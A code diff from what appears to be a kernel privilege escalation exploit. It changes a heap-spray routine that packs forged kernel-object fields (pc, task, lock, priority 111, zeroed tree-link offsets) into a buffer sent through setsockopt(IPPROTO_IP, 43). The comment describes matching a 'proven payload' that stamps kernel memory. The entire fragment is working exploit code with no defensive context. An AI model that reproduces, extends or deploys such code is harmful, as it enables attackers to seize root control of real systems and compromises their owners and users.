@@ -308,10 +308,17 @@ namespace lsprivilege::session::backend {
                 memcpy(buf + 0x88, &af, 2);
                 memcpy(buf + 0x78 + 0x00, &s->pc, 8);
                 memcpy(buf + 0x78 + 0x08, &s->right, 8);
+                const uint64_t zero = 0;
+                /* W_LEFT (0x10) lands on the gsr_source family at 0x88; the
+                 * copy_from_user has already happened, so the setsockopt
+                 * returns an error after stamping, exactly like the proven
+                 * payload. W_DLINE (0x48) is zeroed as well. */
+                memcpy(buf + 0x78 + 0x10, &zero, 8);
                 memcpy(buf + 0x78 + 0x30, &s->task, 8);
                 memcpy(buf + 0x78 + 0x38, &s->lock, 8);
                 uint32_t prio = 111;
                 memcpy(buf + 0x78 + 0x40, &prio, 4);
+                memcpy(buf + 0x78 + 0x48, &zero, 8);
                 errno = 0;
                 const int sr = setsockopt(s->sock, IPPROTO_IP, 43, buf, sizeof(buf));
                 s->stamp_ret = (sr < 0) ? -errno : sr;
